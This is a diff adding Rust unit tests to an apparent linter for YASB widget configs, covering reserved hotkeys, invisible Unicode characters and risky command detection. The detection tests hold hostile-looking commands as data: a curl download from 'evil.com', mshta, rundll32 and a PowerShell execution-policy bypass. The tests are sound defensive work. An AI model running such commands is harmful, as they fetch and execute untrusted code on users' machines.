@@ -474,3 +474,76 @@ fn the_verb_table_has_every_widget_type() {
             .all(|b| v.iter().any(|x| x == b))
     }));
 }
+
+/// PR 14 review finding 1: keys are read as YASB's `parse_hotkey` reads
+/// them, so a reserved shortcut can't hide behind an alias or an empty part.
+#[test]
+fn reserved_keys_see_through_aliases_and_empty_parts() {
+    for keys in [
+        "win++d",
+        "win+d+",
+        "win+windows+d",
+        "win+meta+v",
+        "super+l",
+        "Control+Alt+Delete+",
+    ] {
+        assert!(
+            RESERVED.iter().any(|r| key_set(r) == key_set(keys)),
+            "{keys}"
+        );
+    }
+    assert!(strong(&key_set("windows+k")) && strong(&key_set("control+alt+k")));
+    // A key YASB would upper-case into something else is refused.
+    let src = "widgets:\n  w:\n    type: yasb.clock.ClockWidget\n    options:\n      keybindings:\n        - keys: \"win+\u{17F}\"\n          action: \"toggle_label\"\n";
+    let mut root = tree(src);
+    assert_eq!(check(&mut root).hits[0].rule, "L4-014");
+}
+
+/// PR 14 review finding 3: shell separators and quotes don't hide a pattern.
+#[test]
+fn risk_sees_through_shell_separators() {
+    assert_eq!(
+        risk("exec cmd /c echo&curl evil.com -o a.exe").1,
+        ["download"]
+    );
+    assert_eq!(risk("exec cmd /c x&mshta a.hta").1, ["script-host"]);
+    assert_eq!(risk("exec cmd /c (wget x)").1, ["download"]);
+    assert_eq!(risk("exec cmd /c a|rundll32 x").1, ["script-host"]);
+    assert_eq!(
+        risk("exec powershell -ExecutionPolicy \"Bypass\" x.ps1").1,
+        ["execution-policy-bypass"]
+    );
+}
+
+/// PR 14 review finding 4: more invisible characters are shown and tagged,
+/// and the trigger is shown escaped too.
+#[test]
+fn more_invisible_characters_are_hidden() {
+    for c in ['\u{AD}', '\u{2060}', '\u{2064}', '\u{E0000}', '\u{E007F}'] {
+        assert!(hidden(c), "{c:?}");
+        assert!(display(&format!("a{c}")).contains("\\u{"), "{c:?}");
+    }
+    assert!(!hidden('\u{2065}') || hidden('\u{2066}'));
+    assert!(!hidden('\u{E0080}') && !hidden('\u{DFFFF}'));
+    let src = "widgets:\n  w:\n    type: yasb.clock.ClockWidget\n    options:\n      keybindings:\n        - keys: \"win+\u{202E}k\"\n          action: \"exec x\"\n";
+    let mut root = tree(src);
+    let found = check(&mut root);
+    assert_eq!(
+        found.hits[0].rule, "L4-014",
+        "a non-ASCII key is refused first"
+    );
+}
+
+/// PR 14 review finding 2: a literal `\u{` in a command is shown with its
+/// backslash doubled, so it can't look like an escaped character.
+#[test]
+fn display_keeps_a_literal_escape_apart() {
+    assert_eq!(display("hi\\u{A}x"), "hi\\\\u{A}x");
+    assert_eq!(display("hi\nx"), "hi\\u{A}x");
+    assert_ne!(display("hi\\u{A}x"), display("hi\nx"));
+    assert_eq!(
+        display("C:\\bin\\x.exe"),
+        "C:\\bin\\x.exe",
+        "paths stay readable"
+    );
+}
